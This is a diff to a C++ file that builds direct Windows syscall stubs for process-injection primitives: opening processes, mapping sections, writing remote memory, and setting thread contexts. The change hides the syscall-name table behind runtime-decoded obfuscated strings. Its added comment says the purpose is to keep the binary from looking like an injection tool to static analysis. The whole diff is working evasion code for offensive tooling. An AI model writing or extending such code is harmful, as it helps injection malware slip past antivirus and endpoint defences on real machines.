@@ -1,4 +1,5 @@
 #include "MSNtSyscall.h"
+#include "../platform/MSStringObf.h"
 
 #include <cstdint>
 #include <cstdio>
@@ -35,25 +36,51 @@ constexpr std::size_t kCount = static_cast<std::size_t>(Index::Count);
 constexpr std::size_t kStubStride = 16;
 constexpr NtStatus kFailure = static_cast<NtStatus>(static_cast<std::int32_t>(0xC0000001u));
 
-const char *const kNames[kCount] = {
-   "NtOpenProcess",
-   "NtOpenThread",
-   "NtClose",
-   "NtCreateSection",
-   "NtMapViewOfSection",
-   "NtUnmapViewOfSection",
-   "NtWriteVirtualMemory",
-   "NtReadVirtualMemory",
-   "NtProtectVirtualMemory",
-   "NtQueryVirtualMemory",
-   "NtAllocateVirtualMemory",
-   "NtFreeVirtualMemory",
-   "NtSuspendThread",
-   "NtResumeThread",
-   "NtGetContextThread",
-   "NtSetContextThread",
-   "NtTerminateThread",
-};
+// The syscall names are the loudest thing this image carries - a table of them
+// is what every injection tool looks like to static analysis. Each is a
+// constexpr object, so only its ciphertext reaches .rdata; the plaintext exists
+// for the length of one decode.
+constexpr ObfuscatedString kNtOpenProcess{"NtOpenProcess"};
+constexpr ObfuscatedString kNtOpenThread{"NtOpenThread"};
+constexpr ObfuscatedString kNtClose{"NtClose"};
+constexpr ObfuscatedString kNtCreateSection{"NtCreateSection"};
+constexpr ObfuscatedString kNtMapViewOfSection{"NtMapViewOfSection"};
+constexpr ObfuscatedString kNtUnmapViewOfSection{"NtUnmapViewOfSection"};
+constexpr ObfuscatedString kNtWriteVirtualMemory{"NtWriteVirtualMemory"};
+constexpr ObfuscatedString kNtReadVirtualMemory{"NtReadVirtualMemory"};
+constexpr ObfuscatedString kNtProtectVirtualMemory{"NtProtectVirtualMemory"};
+constexpr ObfuscatedString kNtQueryVirtualMemory{"NtQueryVirtualMemory"};
+constexpr ObfuscatedString kNtAllocateVirtualMemory{"NtAllocateVirtualMemory"};
+constexpr ObfuscatedString kNtFreeVirtualMemory{"NtFreeVirtualMemory"};
+constexpr ObfuscatedString kNtSuspendThread{"NtSuspendThread"};
+constexpr ObfuscatedString kNtResumeThread{"NtResumeThread"};
+constexpr ObfuscatedString kNtGetContextThread{"NtGetContextThread"};
+constexpr ObfuscatedString kNtSetContextThread{"NtSetContextThread"};
+constexpr ObfuscatedString kNtTerminateThread{"NtTerminateThread"};
+
+std::string name_of(std::size_t index)
+{
+   switch (index) {
+      case 0: return kNtOpenProcess.decode();
+      case 1: return kNtOpenThread.decode();
+      case 2: return kNtClose.decode();
+      case 3: return kNtCreateSection.decode();
+      case 4: return kNtMapViewOfSection.decode();
+      case 5: return kNtUnmapViewOfSection.decode();
+      case 6: return kNtWriteVirtualMemory.decode();
+      case 7: return kNtReadVirtualMemory.decode();
+      case 8: return kNtProtectVirtualMemory.decode();
+      case 9: return kNtQueryVirtualMemory.decode();
+      case 10: return kNtAllocateVirtualMemory.decode();
+      case 11: return kNtFreeVirtualMemory.decode();
+      case 12: return kNtSuspendThread.decode();
+      case 13: return kNtResumeThread.decode();
+      case 14: return kNtGetContextThread.decode();
+      case 15: return kNtSetContextThread.decode();
+      case 16: return kNtTerminateThread.decode();
+      default: return {};
+   }
+}
 
 std::once_flag g_once;
 bool g_ready = false;
@@ -170,17 +197,18 @@ bool build_stubs()
 
    DWORD ssns[kCount]{};
    for (std::size_t i = 0; i < kCount; ++i) {
+      const std::string name = name_of(i);
       DWORD rva = 0;
-      if (!read_export_rva(image.data(), image.size(), kNames[i], rva)) {
-         std::fprintf(stderr, "DEBUG export-missing name=%s\n", kNames[i]);
+      if (!read_export_rva(image.data(), image.size(), name.c_str(), rva)) {
+         std::fprintf(stderr, "DEBUG export-missing name=%s\n", name.c_str());
          return false;
       }
       if (!read_ssn(image.data(), image.size(), rva, ssns[i])) {
-         std::fprintf(stderr, "DEBUG ssn-missing name=%s rva=0x%lx\n", kNames[i],
+         std::fprintf(stderr, "DEBUG ssn-missing name=%s rva=0x%lx\n", name.c_str(),
             static_cast<unsigned long>(rva));
          return false;
       }
-      std::fprintf(stderr, "DEBUG ssn name=%s ssn=0x%lx\n", kNames[i],
+      std::fprintf(stderr, "DEBUG ssn name=%s ssn=0x%lx\n", name.c_str(),
          static_cast<unsigned long>(ssns[i]));
    }
 
